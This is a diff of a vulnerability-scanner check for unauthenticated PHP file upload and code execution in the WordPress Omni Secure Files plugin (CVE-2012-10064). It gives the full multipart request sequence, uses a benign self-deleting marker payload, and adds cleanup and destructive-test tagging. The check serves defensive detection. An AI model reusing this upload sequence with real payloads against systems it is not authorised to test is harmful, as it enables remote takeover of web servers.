@@ -3,12 +3,14 @@
 # plupload/examples/upload.php of the Omni Secure Files plugin accepts an upload without a login and stores it
 # under plupload/examples/uploads/ with the given name, where a .php file is run by the web server.
 #
-# Detection (QoD 97, intrusive: one small file is uploaded, then overwritten by an empty one): under the web
+# Detection (QoD 97, destructive: one small file with a random name is uploaded; it deletes itself when run): under the web
 # root, /wordpress and /wp, POST a multipart upload (parts "file" and "name") to
 # <dir>/wp-content/plugins/omni-secure-files/plupload/examples/upload.php with a random .php name and the
-# content <?php print "NOCTIS".(A*B); die; ?> (A, B random); it must answer 200. Then GET
+# content <?php print "NOCTIS".(A*B); @unlink(__FILE__); die; ?> (A, B random); it must answer 200. Then GET
 # <dir>/wp-content/plugins/omni-secure-files/plupload/examples/uploads/<name> must return NOCTIS<A*B>. Only a
-# server that runs the uploaded file computes the product.
+# server that runs the uploaded file computes the product. If it is not run, the file is emptied with a
+# chunks=2&chunk=0 request: upload.php renames a second single-chunk upload of an existing name (name_1), and
+# only overwrites it in chunked mode.
 #
 # Ported from OpenVAS/Greenbone NVT 2012/gb_wordpress_omni_sec_files_file_upload_vuln.nasl (GPL-2.0-only); same
 # requests. Deviation (benign proof): the NASL uploads phpinfo(); this feed prints a computed marker.
@@ -20,15 +22,18 @@ description: |
 
   This check uploads a small PHP file whose output is the product of two random numbers, requests it from the
   uploads directory, and reports the issue when the reply holds the product, which only a server running the
-  uploaded file can compute. The uploaded file is then overwritten with empty content.
-cves: []
+  uploaded file can compute. The uploaded file deletes itself when it runs; when it is not run, it is overwritten with empty content.
+  The check writes to the target, so it only runs when the scan allows destructive tests.
+cves: [CVE-2012-10064]
 severity: critical
 category: rce
 confidence_base: 0.30
-tags: [wordpress, omni-secure-files, file-upload, rce, php, intrusive]
+tags: [wordpress, omni-secure-files, file-upload, rce, php, intrusive, destructive]
 services: [http, https]
 author: noctis
-version: "1.0.0"
+version: "1.1.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2012-10064"
 # Source: OpenVAS/Greenbone NASL 2012/gb_wordpress_omni_sec_files_file_upload_vuln.nasl (GPL-2.0-only)
 
 steps:
@@ -40,10 +45,13 @@ steps:
       let b = rand_int(1000, 9999);
       let file = "noctis" + rand_hex(6) + ".php";
       let boundary = "---------------------------4827543632391";
-      let part = |content| "--" + boundary + "\r\nContent-Disposition: form-data; name=\"file\"; filename=\"" + file + "\";\r\nContent-Type: application/octet-stream\r\n\r\n" + content + "\r\n--" + boundary + "\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\n" + file + "\r\n--" + boundary + "--\r\n";
-      let code = "<?php print \"NOCTIS\".(" + a + "*" + b + "); die; ?>";
-      let up = part.call(code);
-      let clean = part.call("");
+      let part = |content, chunked| {
+        let extra = if chunked { "\r\n--" + boundary + "\r\nContent-Disposition: form-data; name=\"chunk\"\r\n\r\n0\r\n--" + boundary + "\r\nContent-Disposition: form-data; name=\"chunks\"\r\n\r\n2" } else { "" };
+        "--" + boundary + "\r\nContent-Disposition: form-data; name=\"file\"; filename=\"" + file + "\";\r\nContent-Type: application/octet-stream\r\n\r\n" + content + "\r\n--" + boundary + "\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\n" + file + extra + "\r\n--" + boundary + "--\r\n"
+      };
+      let code = "<?php print \"NOCTIS\".(" + a + "*" + b + "); @unlink(__FILE__); die; ?>";
+      let up = part.call(code, false);
+      let clean = part.call("", true);
       #{ want: "NOCTIS" + (a * b), file: file, boundary: boundary,
          up_req: "Content-Length: " + up.len() + "\r\n\r\n" + up,
          clean_req: "Content-Length: " + clean.len() + "\r\n\r\n" + clean }
@@ -55,6 +63,11 @@ steps:
     loop:
       var: dir
       over: ["", "/wordpress", "/wp"]
+
+  - id: init-v
+    action: set_var
+    var_name: v
+    var_value: {ok: false}
 
   - id: init-run
     action: set_var
@@ -82,19 +95,19 @@ steps:
     condition: "u.ok"
     store_as: run
 
-  - id: cleanup
-    action: tcp_connect
-    port: "{{port}}"
-    send: "POST {{dir}}/wp-content/plugins/omni-secure-files/plupload/examples/upload.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.clean_req}}"
-    timeout_secs: 10
-    condition: "u.ok"
-    store_as: cleaned
-
   - id: verdict
     action: script
     store_as: v
     code: |
       #{ ok: u.ok && run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: cleanup
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/omni-secure-files/plupload/examples/upload.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.clean_req}}"
+    timeout_secs: 10
+    condition: "u.ok && !v.ok"
+    store_as: cleaned
 
   - id: report
     action: match
@@ -104,7 +117,7 @@ steps:
     on_match:
       finding:
         title: "WordPress Omni Secure Files upload.php unauthenticated upload and PHP code execution"
-        description: "A PHP file uploaded to the Omni Secure Files upload.php script without any login was served and run from the uploads directory, and the reply returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The uploaded test file was overwritten with empty content afterwards."
+        description: "A PHP file uploaded to the Omni Secure Files upload.php script without any login was served and run from the uploads directory, and the reply returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The uploaded test file deleted itself when it ran."
         remediation: "Remove or update the Omni Secure Files plugin, and delete leftover files from the plupload/examples/uploads directory."
         confidence_delta: 0.65
         qod: 97
